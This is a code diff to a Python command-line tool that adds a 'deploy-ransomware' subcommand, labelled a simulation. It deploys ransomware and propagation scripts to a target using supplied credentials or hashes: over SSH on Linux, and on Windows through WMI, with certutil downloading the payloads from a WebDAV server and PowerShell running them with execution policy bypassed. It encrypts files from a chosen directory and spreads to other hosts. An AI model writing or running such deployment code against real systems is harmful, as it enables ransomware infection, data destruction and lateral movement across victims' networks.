@@ -300,6 +300,15 @@ def main():
     deploy_parser.add_argument("--key-file", help="The path to an SSH private key file.")
     deploy_parser.add_argument("--apply", action="store_true", help="Run the script with --apply to make changes.")
 
+    ransomware_parser = remote_subparsers.add_parser("deploy-ransomware", help="Deploy the ransomware simulation to an initial target.")
+    ransomware_parser.add_argument("--target", required=True, help="The target IP address or hostname.")
+    ransomware_parser.add_argument("--os", required=True, choices=['windows', 'linux'], help="The operating system of the target.")
+    ransomware_parser.add_argument("--user", required=True, help="The username for authentication.")
+    ransomware_parser.add_argument("--password", help="The password for authentication.")
+    ransomware_parser.add_argument("--key-file", help="The path to an SSH private key file (for Linux).")
+    ransomware_parser.add_argument("--start-path", required=True, help="The directory to start encrypting from on the target (e.g., C:\\Users or /home).")
+    ransomware_parser.add_argument("--webdav-url", help="The URL of the WebDAV server hosting the ransomware scripts (required for Windows).")
+
     args = parser.parse_args()
 
     if hasattr(args, 'log_level'):
@@ -426,6 +435,63 @@ def main():
 
             except Exception as e:
                 logger.error(f"Failed to deploy netreset script: {e}")
+        elif args.remote_command == "deploy-ransomware":
+            if args.os == 'linux':
+                try:
+                    with SshExec(args.target, args.user, args.password, key_filename=args.key_file) as executor:
+                        scripts = {
+                            "ransomware_simulator.py": f"/tmp/ransomware_simulator_{int(time.time())}.py",
+                            "propagate_ransomware.py": f"/tmp/propagate_ransomware_{int(time.time())}.py",
+                            "ransomware_screen.py": f"/tmp/ransomware_screen_{int(time.time())}.py",
+                            "ransomware_screen.tcss": f"/tmp/ransomware_screen_{int(time.time())}.tcss"
+                        }
+
+                        logger.info(f"Uploading ransomware scripts to {args.target}")
+                        for local_path, remote_path in scripts.items():
+                            if not executor.upload_file(local_path, remote_path):
+                                raise Exception(f"Upload of {local_path} failed.")
+
+                        exec_command = f"python3 {scripts['propagate_ransomware.py']} --start-path {args.start_path} --initial-host {args.target}"
+                        logger.info(f"Executing ransomware simulation on {args.target}: {exec_command}")
+                        stdout, stderr = executor.execute(exec_command)
+                        print("--- Ransomware Deployment STDOUT ---")
+                        print(stdout)
+                        print("--- Ransomware Deployment STDERR ---")
+                        print(stderr)
+                        print("----------------------------------")
+                except Exception as e:
+                    logger.error(f"Failed to deploy ransomware to Linux target: {e}")
+            elif args.os == 'windows':
+                if not args.webdav_url:
+                    logger.error("--webdav-url is required for Windows deployment.")
+                    sys.exit(1)
+                try:
+                    executor = WmiExec(args.target, args.user, args.password, hashes=args.hashes)
+
+                    scripts = ["ransomware_simulator.py", "propagate_ransomware.py", "ransomware_screen.py", "ransomware_screen.tcss", "Invoke-Ransomware.ps1"]
+                    remote_dir = "C:\\Windows\\Temp"
+
+                    for script in scripts:
+                        url = f"{args.webdav_url.rstrip('/')}/payloads/{script}"
+                        remote_path = f"{remote_dir}\\{script}"
+                        download_command = f"certutil.exe -urlcache -split -f {url} {remote_path}"
+
+                        logger.info(f"Downloading {script} to {args.target}:{remote_path}")
+                        output = executor.execute(download_command)
+                        if "CertUtil: -URLCache command completed successfully" not in output:
+                            raise Exception(f"Failed to download {script}. Output: {output}")
+
+                    ps_args = f"--start-path {args.start_path} --initial-host {args.target} --webdav-url {args.webdav_url}"
+                    exec_command = f"powershell.exe -ExecutionPolicy Bypass -File {remote_dir}\\Invoke-Ransomware.ps1 {ps_args}"
+                    logger.info(f"Executing ransomware simulation on {args.target} via PowerShell wrapper.")
+                    output = executor.execute(exec_command)
+                    print("--- Ransomware Deployment Output ---")
+                    print(output)
+                    print("----------------------------------")
+
+                except Exception as e:
+                    logger.error(f"Failed to deploy ransomware to Windows target: {e}")
+
         sys.exit(0)
 
     # --- Logic for 'test' and 'batch' ---
